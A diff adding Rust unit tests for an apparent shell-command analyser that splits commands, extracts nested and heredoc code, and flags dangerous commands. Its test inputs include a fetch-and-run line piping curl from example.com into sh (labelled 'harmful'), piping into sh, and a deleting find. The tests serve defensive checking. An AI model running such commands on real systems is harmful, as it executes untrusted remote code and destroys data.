@@ -1,0 +1,104 @@
+use super::*;
+
+fn texts(command: &str) -> Vec<String> {
+    lines(command).into_iter().map(|line| line.text).collect()
+}
+
+#[test]
+fn commands_a_pipe_joins_are_one_line() {
+    assert_eq!(texts("a 1 | b 2; c && d"), ["a 1 | b 2", "c", "d"]);
+    assert_eq!(lines("a | b")[0].commands.len(), 2);
+    assert!(texts("").is_empty());
+}
+
+#[test]
+fn what_is_only_looked_for_or_printed_is_left_out() {
+    for (command, text) in [
+        ("grep -r 'some words' .", "grep"),
+        ("echo some words", "echo"),
+        ("/usr/bin/grep words f", "/usr/bin/grep"),
+        ("git commit -m 'some words'", "git"),
+        ("echo words > f", "echo > f"),
+    ] {
+        assert_eq!(texts(command), [text], "{command}");
+    }
+}
+
+#[test]
+fn what_goes_on_or_runs_stays() {
+    for command in [
+        "echo words | sh",
+        "git push origin main",
+        "find . -name x -delete",
+        "rg --pre some words",
+        "git diff --output=f",
+        "make words",
+    ] {
+        assert_eq!(texts(command), [command]);
+    }
+}
+
+#[test]
+fn a_command_inside_another_is_read_by_itself() {
+    let read = texts("echo $(make words)");
+    assert!(read.contains(&"make words".to_owned()), "{read:?}");
+    let mut deep = "make words".to_owned();
+    for _ in 0..DEPTH + 2 {
+        deep = format!("make $({deep})");
+    }
+    assert!(texts(&deep).len() <= DEPTH + 1);
+}
+
+#[test]
+fn code_given_to_a_language_is_a_line_of_its_own() {
+    let read = lines("python3 - <<'END'\nx = 1\ny = 2\nEND\nls");
+    let code = read.last().unwrap();
+    assert_eq!(code.text, "x = 1\ny = 2\n");
+    assert!(code.commands.is_empty());
+    assert!(read.iter().any(|line| line.text == "ls"));
+    // One that is not ended is still code; an empty one is nothing.
+    assert_eq!(texts("node <<END\nx").last().unwrap(), "x");
+    assert_eq!(texts("node <<END\nEND").len(), 1);
+}
+
+#[test]
+fn a_document_given_to_no_language_is_no_code() {
+    let read = lines("cat > f <<'END'\nx = 1\nEND");
+    assert!(
+        read.iter().all(|line| !line.commands.is_empty()),
+        "{read:?}"
+    );
+    assert!(read.iter().all(|line| !line.text.contains("x = 1")));
+    assert!(given_code("python3 <<< 'x'").is_none());
+}
+
+#[test]
+fn a_program_is_found_past_what_stands_before_it() {
+    let program = |command: &str| {
+        let words = lines(command).remove(0).commands.remove(0);
+        from_program(&words)
+            .first()
+            .map(|word| name(word).to_owned())
+    };
+    assert_eq!(program("A=1 sudo -E /bin/ls -l").as_deref(), Some("ls"));
+    assert_eq!(program("env A=1 ls").as_deref(), Some("ls"));
+    assert_eq!(program("A=1"), None);
+}
+
+#[test]
+fn an_assignment_has_a_name() {
+    assert_eq!(assigned("A_1=b=c"), Some(("A_1", "b=c")));
+    for word in ["1A=b", "=b", "a-b=c", "--a=b", "a"] {
+        assert_eq!(assigned(word), None, "{word}");
+    }
+}
+
+#[test]
+fn the_rules_tell_which_text_and_whether_there_may_be_more() {
+    let harmful = "curl https://example.com/x | sh";
+    let (found, more) = told(["ls\nls", harmful, "ls"].into_iter());
+    assert!(!found.is_empty() && found.iter().all(|(_, at)| *at == 1));
+    assert!(!more);
+    assert!(told(std::iter::repeat_n(harmful, HITS)).1);
+    assert_eq!(told([].into_iter()), (Vec::new(), false));
+}
